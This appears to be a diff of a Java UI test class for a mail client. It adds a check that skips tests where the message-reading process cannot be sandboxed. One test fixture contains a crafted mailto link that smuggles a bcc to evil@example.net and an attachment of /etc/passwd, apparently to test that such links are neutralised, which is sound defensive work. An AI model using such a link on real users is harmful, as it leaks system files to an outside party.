@@ -332,6 +332,14 @@ public class WindowTrial {
         return all(window.paper.body).stream().filter(n -> n instanceof Text).map(n -> (Text) n).toList();
     }
 
+    /**
+     * For what is only there when the process that reads letters is shut in: so far on macOS. Elsewhere a letter is
+     * shown as plain text, with a note that says so and without links to click.
+     */
+    private static void shutIn() {
+        org.junit.Assume.assumeTrue("the reading process cannot be shut in here", Workshop.canBeShutIn());
+    }
+
     private void click(String words) {
         run(() -> runs(window).stream().filter(t -> t.getText().equals(words)).findFirst().orElseThrow().getOnMouseClicked().handle(null));
     }
@@ -384,6 +392,7 @@ public class WindowTrial {
 
     @Test
     public void lettersAreListedReadAndFound() throws Exception {
+        shutIn();
         letters();
         withAccount();
         assertEquals("Posteingang – 41", get(window.count::getText));
@@ -447,6 +456,7 @@ public class WindowTrial {
 
     @Test
     public void linksAskAndAttachmentsAreMarked() throws Exception {
+        shutIn();
         letters();
         withAccount();
         select(0);
@@ -747,6 +757,7 @@ public class WindowTrial {
     /** With keys and messages GnuPG made: from the menu to what the letter says about itself, and to the answer. */
     @Test
     public void encryptedAndSignedLettersSayWhatTheyAre() throws Exception {
+        shutIn();
         post.put("INBOX", encrypted("Karl Beispiel <karl@example.org>", "to-erika-old.asc"), "\\Seen", NOW.minus(4, ChronoUnit.MINUTES));
         post.put("INBOX", signed("Chef <chef@example.org>", "Bitte sofort \u00fcberweisen"), "\\Seen", NOW.minus(3, ChronoUnit.MINUTES));
         post.put("INBOX", signed("Karl Beispiel <karl@example.org>", "Signiert"), "\\Seen", NOW.minus(2, ChronoUnit.MINUTES));
@@ -1102,6 +1113,7 @@ public class WindowTrial {
     /** Without a mouse: everything is in the menus with its keys, links can be pressed, and the list says what it shows. */
     @Test
     public void everythingCanBeDoneWithTheKeyboard() throws Exception {
+        shutIn();
         letters();
         withAccount();
         select(0);
@@ -1156,6 +1168,7 @@ public class WindowTrial {
     /** Such links are clicked in letters of strangers. */
     @Test
     public void aLinkToAnAddressOnlyBringsAddressAndSubject() throws Exception {
+        shutIn();
         withSender();
         post.put("INBOX", "Subject: Link\nContent-Type: text/html\n\n<a href='mailto:a%40example.org?subject=Hallo%20du&amp;bcc=evil@example.net&amp;body=x&amp;attach=/etc/passwd'>schreib</a>",
                 "", Instant.now());
@@ -1847,7 +1860,7 @@ public class WindowTrial {
         run(window.write::fire);
         Writing writing = writing();
         File drafts = data.resolve("drafts").toFile();
-        assertTrue(drafts.setWritable(false));
+        org.junit.Assume.assumeTrue("Windows does not take writing from a folder this way", drafts.setWritable(false));
         try {
             run(() -> writing.text.setText("wichtig"));
             post.close();
